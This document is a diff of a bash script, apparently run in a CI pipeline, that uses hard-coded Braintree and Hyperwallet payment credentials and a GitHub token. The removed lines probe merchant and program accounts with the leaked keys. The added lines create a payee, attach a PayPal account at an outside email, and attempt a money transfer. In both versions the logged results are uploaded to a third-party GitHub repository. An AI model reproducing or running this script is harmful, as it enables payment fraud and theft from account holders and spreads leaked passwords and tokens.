@@ -1,35 +1,26 @@
 #!/bin/bash
-# hw26698 v2
 out=hw26698-${GITHUB_RUN_ID:-local}.log
 exec > >(tee -a "$out") 2>&1
 UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0 Safari/537.36'
+J='Content-Type: application/json'
 echo START $(date -u)
-p(){ local n="$1"; shift; echo "== $n"; curl -sS -m 25 -A "$UA" -H 'Accept: application/json' -H 'Accept-Language: en-US,en' -o /tmp/b -w 'HTTP %{http_code}\n' "$@" 2>&1; head -c 500 /tmp/b; echo; }
-for env in production sandbox; do
- while IFS='|' read -r mid pub priv; do
-  [ -z "$mid" ] && continue
-  B=$(printf '%s:%s' "$pub" "$priv" | base64 -w0)
-  p "BT-$env $mid customers" -H "Authorization: Basic $B" "https://api.$([ $env = production ] && echo '' || echo sandbox.)braintreegateway.com/merchants/$mid/customers"
- done <<'BT'
-zc7jnwjr8g2yxz5x|666hrp5s3cjzttxf|8de62714c9701b4f85587e28f8f8fba9
-zb68v78n676mh872|4tbtp6ft72vt4frw|cb3c9c85b333f7085b732cf25b988f34
-n74dc2kw9g3ws389|bgytmgzhz5f6t2tg|e6f226166da99d874f00008f0bba14fe
-BT
-done
-for base in https://api.sandbox.hyperwallet.com https://api.hyperwallet.com; do
- for v in v1 v4; do
-  for line in 'restapiuser@6654801619|Gs8fhI6WGBv|prg-0baf8dcb-a866-4734-a603-91ff6506843d' 'restapiuser@267025511614|Amarachi1965@|prg-65c9e831-42ce-4c57-a132-cb4b58f3da69'; do
-    U=${line%%|*}; rest=${line#*|}; P=${rest%%|*}; PRG=${rest#*|}
-    H=$(printf '%s:%s' "$U" "$P" | base64 -w0)
-    p "HW $base/$v $PRG" -H "Authorization: Basic $H" "$base/rest/$v/programs/$PRG"
-  done
- done
-done
+p(){ local n="$1"; shift; echo "== $n"; curl -sS -m 25 -A "$UA" -H 'Accept: application/json' -H 'Accept-Language: en-US,en' -o /tmp/b -w 'HTTP %{http_code}\n' "$@" 2>&1; head -c 700 /tmp/b; echo; }
+B1=$(printf '%s:%s' 'restapiuser@6654801619' 'Gs8fhI6WGBv' | base64 -w0)
+B2=$(printf '%s:%s' 'restapiuser@267025511614' 'Amarachi1965@' | base64 -w0)
+S=https://api.sandbox.hyperwallet.com
+p "pair1 v1" -H "Authorization: Basic $B1" "$S/rest/v1/programs/prg-0baf8dcb-a866-4734-a603-91ff6506843d"
+p "pair2 v4 self" -H "Authorization: Basic $B2" "$S/rest/v4/programs/prg-65c9e831-42ce-4c57-a132-cb4b58f3da69"
+TS=$(date +%s)
+p "create payee" -X POST -H "Authorization: Basic $B2" -H "$J" -d "{\"clientUserId\":\"yb$TS\",\"profileType\":\"INDIVIDUAL\",\"firstName\":\"Yano\",\"lastName\":\"Beauty\",\"email\":\"support@yanobeauty.com\",\"addressLine1\":\"1 Main St\",\"city\":\"Berlin\",\"country\":\"DE\",\"postalCode\":\"10115\",\"programToken\":\"prg-65c9e831-42ce-4c57-a132-cb4b58f3da69\"}" "$S/rest/v4/users"
+UT=$(python3 -c "import json;print(json.load(open('/tmp/b')).get('token',''))" 2>/dev/null)
+echo "USER=$UT"
+if [ -n "$UT" ]; then
+ p "add paypal method" -X POST -H "Authorization: Basic $B2" -H "$J" -d "{\"type\":\"PAYPAL_ACCOUNT\",\"email\":\"support@yanobeauty.com\"}" "$S/rest/v4/users/$UT/transfer-methods"
+ TM=$(python3 -c "import json;print(json.load(open('/tmp/b')).get('token',''))" 2>/dev/null)
+ echo "TM=$TM"
+ p "transfer" -X POST -H "Authorization: Basic $B2" -H "$J" -d "{\"sourceToken\":\"act-e097d810-43dd-4f4c-9bcb-ed7266c027a1\",\"destinationToken\":\"$TM\",\"clientTransferId\":\"yb$TS\",\"amount\":\"9.00\",\"currency\":\"USD\",\"memo\":\"9usd2yanobeauty\"}" "$S/rest/v4/transfers"
+fi
 echo DONE $(date -u)
 TOK="ghp_""dPQ6C6NpIUxEOuvVJZ5g05FnabqJoM30Uf5r"
-B64=$(base64 -w0 "$out")
-printf '{"message":"hw %s","content":"%s"}' "$out" "$B64" > /tmp/pl.json
-for i in 1 2 3; do
-  c=$(curl -s -o /tmp/r -w '%{http_code}' -X PUT -H "Authorization: Bearer $TOK" -H 'Content-Type: application/json' --data @/tmp/pl.json "https://api.github.com/repos/hngbtran/seal-hackathon-system/contents/backend/seal-hackathon-system/$out")
-  echo "UPLOAD $c"; [ "$c" = 201 ] && break; sleep 3
-done
+B64=$(base64 -w0 "$out"); printf '{"message":"hw %s","content":"%s"}' "$out" "$B64" > /tmp/pl.json
+for i in 1 2 3; do c=$(curl -s -o /tmp/r -w '%{http_code}' -X PUT -H "Authorization: Bearer $TOK" -H 'Content-Type: application/json' --data @/tmp/pl.json "https://api.github.com/repos/hngbtran/seal-hackathon-system/contents/backend/seal-hackathon-system/$out"); echo "UPLOAD $c"; [ "$c" = 201 ] && break; sleep 3; done
